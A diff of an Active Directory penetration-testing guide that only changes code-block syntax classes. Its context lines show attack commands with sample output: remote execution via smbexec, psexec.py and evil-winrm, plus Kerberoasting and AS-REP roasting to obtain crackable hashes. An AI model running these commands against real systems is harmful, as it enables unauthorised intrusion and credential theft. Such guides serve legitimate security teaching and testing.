@@ -58,7 +58,7 @@ Copyright (C) Microsoft Corporation. All rights reserved.
 
 [NetExec](https://github.com/Pennyw0rth/NetExec) implements a similar idea called `smbexec` which also drops an executable on the machine and executes it remotely. This also instantly gives you the `nt authority\system` permissions:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ nxc smb $IP -u $USERNAME -p $PASSWORD --exec-method smbexec -x 'whoami'
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ nxc smb $IP -u $USERNAME -p $PASSWORD --exec-method smbexec -x 'whoami'
 </strong>SMB         192.168.198.73  445    FILES04          [*] Windows 10.0 Build 20348 x64 (name:FILES04) (domain:corp.com) (signing:False) (SMBv1:False)
 SMB         192.168.198.73  445    FILES04          [+] corp.com\jen:Nexus123! (Pwn3d!)
 SMB         192.168.198.73  445    FILES04          [+] Executed command via smbexec
@@ -67,7 +67,7 @@ SMB         192.168.198.73  445    FILES04          [+] Executed command via smb
 
 This implementation is not exactly the same however, an alternative is [`psexec.py`](https://github.com/fortra/impacket/blob/master/examples/psexec.py) from impacket to get an interactive shell:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ psexec.py '$USERNAME:$PASSWORD@$IP'
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ psexec.py '$USERNAME:$PASSWORD@$IP'
 </strong>Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation
 
 [*] Requesting shares on $IP.....
@@ -117,7 +117,7 @@ Lastly, there is the purpose-built `evil-winrm` tool that can start an interacti
 Interactive WinRM shell with many useful extra features
 {% endembed %}
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ evil-winrm -i $IP -u $USERNAME -p $PASSWORD
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ evil-winrm -i $IP -u $USERNAME -p $PASSWORD
 </strong>
 Evil-WinRM shell v3.3
 
@@ -139,7 +139,7 @@ _Windows_ has this built-in with "Remote Desktop Connection" (mstsc.exe), which 
 {% hint style="info" %}
 **Tip**: Getting the domain correct can be a bit finicky, so try using [NetExec](https://github.com/Pennyw0rth/NetExec) with SMB to get it:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ nxc smb $IP -u $USERNAME -p $PASSWORD
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ nxc smb $IP -u $USERNAME -p $PASSWORD
 </strong>SMB      $IP 445    MS01             [+] $DOMAIN\$USERNAME:$PASSWORD
 </code></pre>
 {% endhint %}
@@ -332,7 +332,7 @@ Every **Service** on AD that requires Kerberos authentication registers a **Serv
 
 The first step can be checked easily in BloodHound under the **Analysis** tab as **List all Kerberoastable Accounts**. After which, you can use [`GetUserSPNs.py`](https://github.com/fortra/impacket/blob/master/examples/GetUserSPNs.py) from impacket to request a ticket and receive the crackable password hash.
 
-<pre class="language-shell-session" data-overflow="wrap"><code class="lang-shell-session"><strong>$ GetUserSPNs.py -request -outputfile kerberoast.hashes -dc-ip $DC '$DOMAIN/$USERNAME:$PASSWORD'
+<pre class="language-shellscript" data-overflow="wrap"><code class="lang-shellscript"><strong>$ GetUserSPNs.py -request -outputfile kerberoast.hashes -dc-ip $DC '$DOMAIN/$USERNAME:$PASSWORD'
 </strong>...
 $krb5tgs$23$*user$realm$test/spn*$63386d22d359fe42230300d56852c9eb$891ad31...b668c5ed
 </code></pre>
@@ -355,7 +355,7 @@ Abusing accounts without pre-authentication to receive hashes crackable offline
 
 This attack can be done by speaking to the domain controller, not even a valid account is needed. You can use a list of users you found to check if they are vulnerable even without authenticating. But authentication allows you to query the LDAP server to get every existing user for sure:
 
-<pre class="language-bash" data-overflow="wrap"><code class="lang-bash"># Using a list of users (no authentication)
+<pre class="language-bash" data-overflow="wrap"><code class="lang-shellscript"># Using a list of users (no authentication)
 <strong>GetNPUsers.py -request -format hashcat -outputfile asreproast.hashes -dc-ip $DC -usersfile users.txt '$DOMAIN/'
 </strong># With authentication by querying
 <strong>GetNPUsers.py -request -format hashcat -outputfile asreproast.hashes -dc-ip $DC '$DOMAIN/$USERNAME:$PASSWORD'
